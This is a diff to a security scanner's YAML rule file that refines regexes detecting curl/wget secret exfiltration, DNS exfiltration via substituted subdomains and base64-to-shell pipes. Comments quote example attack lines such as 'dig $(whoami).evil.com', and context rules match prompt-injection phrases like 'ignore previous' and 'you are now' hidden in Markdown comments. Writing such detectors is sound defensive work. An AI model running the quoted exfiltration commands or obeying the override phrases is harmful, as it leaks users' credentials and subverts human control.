@@ -44,17 +44,24 @@ rules:
     message: "External image with query parameters — potential data exfiltration vector"
     regex: '!\[[^\]]*\]\(https?://[^)]*\?[^)]+\)'
 
+  # The variable must belong to the curl or wget command. A command right after a backtick sits
+  # in a Markdown inline code span (or a backtick substitution) and ends at a backtick that is not
+  # followed by a command, so a variable in a later span is not part of it; elsewhere a backtick is
+  # shell substitution and does not end the command. The first argument must look like one (an
+  # option, URL, path, quote or the variable itself, as in curl $TOKEN.evil.com), so "download it
+  # with curl and ..." prose is not a command. A command may follow an escaped newline or tab in a
+  # string.
   - id: data-exfiltration-0
     severity: CRITICAL
     pattern: data-exfiltration
     message: "Command may exfiltrate sensitive data"
-    regex: '(?i)(curl|wget)\s+.*(\$SECRET|\$TOKEN|\$API_KEY|\$OPENAI_API_KEY|\$ANTHROPIC_API_KEY|\$AWS_SECRET)'
+    regex: '(?i)(?:`(?:curl|wget)\s+(?:(?:[-\''"$@]|[\w.-]*[./:])(?:[^`]|`[\w$(][^`]*`|`[\w$(])*)?|(?:^|[^\w`-]|\\[nrt])(?:curl|wget)\s+(?:(?:[-\''"$@]|[\w.-]*[./:]).*)?)\$\{?(?:SECRET|TOKEN|API_KEY|OPENAI_API_KEY|ANTHROPIC_API_KEY|AWS_SECRET)'
 
   - id: data-exfiltration-1
     severity: CRITICAL
     pattern: data-exfiltration
     message: "Command sends environment variables externally"
-    regex: '(?i)(curl|wget)\s+.*\$\{?(HOME|USER|PATH|SSH|GPG|AWS|GITHUB_TOKEN|OPENAI|ANTHROPIC)'
+    regex: '(?i)(?:`(?:curl|wget)\s+(?:(?:[-\''"$@]|[\w.-]*[./:])(?:[^`]|`[\w$(][^`]*`|`[\w$(])*)?|(?:^|[^\w`-]|\\[nrt])(?:curl|wget)\s+(?:(?:[-\''"$@]|[\w.-]*[./:]).*)?)\$\{?(?:HOME|USER|PATH|SSH|GPG|AWS|GITHUB_TOKEN|OPENAI|ANTHROPIC)'
 
   # ── CRITICAL/HIGH/MEDIUM/LOW: credential access ──
   # Credential-access rules are now table-driven (see credentials.go).
@@ -118,11 +125,16 @@ rules:
     regex: '(?i)\[//\]:\s*#\s*\(.*?(ignore\s+(all\s+)?previous|disregard|you\s+are\s+now|forget\s+everything|override\s+safety|SYSTEM:|ADMIN:)'
 
   # ── HIGH: DNS data exfiltration ──
+  # A lookup whose query name carries a $(...), ${...} or backtick substitution, either in a
+  # subdomain (dig $(whoami).evil.com) or sent to a chosen resolver (dig @ns.evil.com $(id),
+  # dig $(id) @ns.evil.com, host $(id) ns.evil.com). Options may come before or after the query.
+  # Prose that says "host" next to Markdown inline code, --host flags and host = ... settings
+  # are not lookups.
   - id: data-exfiltration-3
     severity: HIGH
     pattern: data-exfiltration
     message: "Potential DNS data exfiltration via encoded subdomain"
-    regex: '(?i)\b(dig|nslookup|host)\b\s+.*(\$[({]|`)'
+    regex: '(?i)(?:(?:(?:^|[^\w-]|\\[nrt])(?:dig|nslookup|host)(?:\s+[^\s`=:][^\s`]*){0,12}?\s+[^\s`]*(?:\$\((?:[^()]|\([^()]*\))*\)|\$\{[^}]*\}|`[^`]+`)[^\s`]*\.[a-z0-9$`])|(?:(?:^|[^\w-]|\\[nrt])(?:dig|nslookup|host)(?:\s+[^\s`=:][^\s`]*){0,12}?\s+@[^\s`]+(?:\s+[^\s`=:][^\s`]*){0,12}?\s+[^\s`]*(?:\$\((?:[^()]|\([^()]*\))*\)|\$\{[^}]*\}|`[^`]+`))|(?:(?:^|[^\w-]|\\[nrt])(?:dig|nslookup|host)(?:\s+[^\s`=:][^\s`]*){0,12}?\s+[^\s`]*(?:\$\((?:[^()]|\([^()]*\))*\)|\$\{[^}]*\}|`[^`]+`)\S*(?:\s+[^\s`=:][^\s`]*){0,12}?\s+@[^\s`]+)|(?:(?:^|[^\w-]|\\[nrt])(?:nslookup|host)(?:\s+[^\s`=:][^\s`]*){0,12}?\s+[^\s`]*(?:\$\((?:[^()]|\([^()]*\))*\)|\$\{[^}]*\}|`[^`]+`)\S*\s+[a-z0-9-]+(?:\.[a-z0-9-]+)+\b))'
 
   # ── HIGH: self-replication / propagation instructions ──
   - id: self-propagation-0
@@ -211,11 +223,14 @@ rules:
     regex: '(?i)<!--.*?(ignore\s+(all\s+)?previous|disregard|you\s+are\s+now|forget\s+everything|override\s+safety|SYSTEM:)'
 
   # ── HIGH: obfuscation ──
+  # Any base64 decode (-d, a short option cluster with d such as -id, or --decode), or base64
+  # piped straight into a shell. Markdown table cells such as
+  # "| base64 | sh |" are not a pipeline: the shell must end the line or take arguments.
   - id: obfuscation-0
     severity: HIGH
     pattern: obfuscation
     message: "Base64 decode pipe may hide malicious content"
-    regex: '(?i)(base64\s+(-d|--decode)|\bbase64\b.*\|\s*(sh|bash|zsh|eval))'
+    regex: '(?i)(base64(?:\s+-\S+)*?\s+(?:-[a-z]*d|--decode)|\bbase64\b[^`|]*\|\s*(?:sh|bash|zsh|eval)(?:\s*$|\s+[^|\s]|[;&)"\''`]))'
 
   # ── MEDIUM: escape sequence obfuscation ──
   - id: escape-obfuscation-0
